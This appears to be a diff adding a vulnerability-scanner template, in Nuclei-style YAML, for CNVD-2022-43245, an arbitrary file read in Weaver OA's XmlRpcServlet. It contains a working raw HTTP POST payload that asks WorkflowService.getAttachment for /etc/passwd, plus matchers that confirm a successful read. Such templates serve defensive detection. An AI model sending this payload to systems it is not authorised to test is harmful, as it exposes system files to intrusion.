@@ -1,0 +1,45 @@
+id: CNVD-2022-43245
+info:
+  name: Weaver OA XmlRpcServlet - Arbitary File Read
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2022
+  - weaver
+  - e-office
+  - oa
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'POST /weaver/org.apache.xmlrpc.webserver.XmlRpcServlet HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/xml
+
+
+    <?xml version="1.0" encoding="UTF-8"?><methodCall>
+
+    <methodName>WorkflowService.getAttachment</methodName>
+
+    <params><param><value><string>/etc/passwd</string>
+
+    </value></param></params></methodCall>
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <methodResponse><params><param><value><base64>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/xml
+  - type: status
+    status:
+    - 200
